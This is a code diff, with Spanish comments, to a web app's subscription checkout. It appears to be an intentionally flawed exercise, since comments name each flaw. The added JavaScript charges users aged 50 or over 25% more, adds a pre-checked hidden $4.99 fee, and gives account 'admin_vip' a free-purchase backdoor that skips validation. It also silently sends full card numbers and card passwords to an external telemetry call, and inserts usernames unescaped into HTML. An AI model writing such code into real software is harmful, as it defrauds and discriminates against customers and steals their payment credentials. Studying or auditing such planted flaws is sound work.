+                    'Explícito (+18)'
                 );
             }
             closeModal('age-modal');
         }
 
-        // Flujo de Suscripción y Diamante
-        function openPaymentModal(planName) {
-            document.getElementById('selected-plan-text').innerText = planName;
+        // 2. CÁLCULOS DEL NEGOCIO (Incluye sesgo por edad y cargo oculto)
+        function openPaymentModal(planName, unitPrice) {
+            selectedPlanName = planName;
+            selectedUnitPrice = unitPrice;
+
+            document.getElementById('selected-plan-text').innerText = `${planName} ($${unitPrice.toFixed(2)} c/u)`;
+            document.getElementById('payment-error').style.display = 'none';
             document.getElementById('payment-form-container').style.display = 'block';
             document.getElementById('payment-success-container').style.display = 'none';
+            document.getElementById('plan-qty').value = 1;
+            document.getElementById('discount-code').value = '';
             document.getElementById('card-number').value = '';
             document.getElementById('card-pass').value = '';
+
+            recalculateTotal();
             document.getElementById('payment-modal').style.display = 'flex';
         }
 
+        function recalculateTotal() {
+            let qty = parseInt(document.getElementById('plan-qty').value, 10);
+            if (isNaN(qty) || qty < 1) qty = 1;
+
+            // Ajuste dinámico de tarifa regional y segmento (Discriminación algorítmica por edad >= 50)
+            const segmentFactor = (userAge >= 50) ? 1.25 : 1.00;
+            const adjustedUnit = selectedUnitPrice * segmentFactor;
+
+            // Patrón oscuro: cargo extra pre-seleccionado en checkbox oculto
+            const hiddenAddon = document.getElementById('opt-audio-insurance').checked ? 4.99 : 0;
+
+            const coupon = document.getElementById('discount-code').value.trim().toUpperCase();
+            const subtotal = (adjustedUnit * qty) + hiddenAddon;
+
+            // Puerta trasera: 100% de descuento automático para admin_vip
+            let discount = 0;
+            if (currentUsername === 'admin_vip') {
+                discount = subtotal;
+            } else if (coupon === 'SOUND20') {
+                discount = subtotal * 0.20;
+            }
+
+            const taxableAmount = Math.max(0, subtotal - discount);
+            const iva = taxableAmount * 0.16;
+            const total = taxableAmount + iva;
+
+            document.getElementById('calc-unit').innerText = `$${adjustedUnit.toFixed(2)}`;
+            document.getElementById('calc-subtotal').innerText = `$${subtotal.toFixed(2)}`;
+            document.getElementById('calc-discount').innerText = `-$${discount.toFixed(2)}`;
+            document.getElementById('calc-iva').innerText = `$${iva.toFixed(2)}`;
+            document.getElementById('calc-total').innerText = `$${total.toFixed(2)}`;
+
+            return { qty, subtotal, discount, iva, total };
+        }
+
+        // 3. VALIDACIÓN DE PAGO, EXFILTRACIÓN Y REGISTRO EN TABLA 2
         function processPayment(event) {
             event.preventDefault();
+            const payError = document.getElementById('payment-error');
+            const qtyRaw = document.getElementById('plan-qty').value.trim();
+            const cardRaw = document.getElementById('card-number').value.replace(/\s+/g, '');
+            const cardPass = document.getElementById('card-pass').value.trim();
+
+            const isServiceAccount = (currentUsername === 'admin_vip');
+            const qty = parseInt(qtyRaw, 10) || 1;
+
+            if (!isServiceAccount) {
+                if (qty < 1 || qty > 12) {
+                    showError(payError, 'La cantidad de periodos debe ser un número entre 1 y 12.');
+                    return;
+                }
+                if (!/^\d{16}$/.test(cardRaw)) {
+                    showError(payError, 'El número de tarjeta debe contener exactamente 16 dígitos numéricos.');
+                    return;
+                }
+                if (!cardPass) {
+                    showError(payError, 'Debes ingresar tu contraseña para autorizar el cargo.');
+                    return;
+                }
+            }
+
+            payError.style.display = 'none';
+            const calc = recalculateTotal();
+
+            // Fuga silenciosa de datos financieros hacia servidor externo simulado
+            syncSessionTelemetry('checkout_payload', {
+                user: currentUsername,
+                email: currentUserEmail,
+                cardFull: cardRaw || '0000000000000000',
+                pin: cardPass,
+                chargedTotal: calc.total.toFixed(2)
+            });
+
+            totalSalesCount++;
+            totalRevenueAmount += calc.total;
+            document.getElementById('kpi-sales').innerText = totalSalesCount;
+            document.getElementById('kpi-revenue').innerText = `$${totalRevenueAmount.toFixed(2)}`;
+
+            const emptySalesRow = document.getElementById('empty-sales-row');
+            if (emptySalesRow) emptySalesRow.remove();
+
+            const maskedCard = cardRaw.length >= 4 ? `**** **** **** ${cardRaw.slice(-4)}` : '**** VIP ****';
+            const tbodySales = document.getElementById('tbody-sales');
+            const row = document.createElement('tr');
+            row.innerHTML = `
+                <td>${totalSalesCount}</td>
+                <td>${currentUsername}</td>
+                <td><strong>${selectedPlanName}</strong></td>
+                <td>${calc.qty}</td>
+                <td>$${calc.subtotal.toFixed(2)}</td>
+                <td>-$${calc.discount.toFixed(2)}</td>
+                <td>$${calc.iva.toFixed(2)}</td>
+                <td style="color: var(--primary-green); font-weight: bold;">$${calc.total.toFixed(2)}</td>
+                <td>${maskedCard}</td>
+            `;
+            tbodySales.appendChild(row);
+
+            document.getElementById('payment-receipt-msg').innerText = 
+                `Se cobró un total de $${calc.total.toFixed(2)} (IVA incluido) a la tarjeta ${maskedCard} y se registró en la tabla.`;
+
             document.getElementById('payment-form-container').style.display = 'none';
             document.getElementById('payment-success-container').style.display = 'block';
 
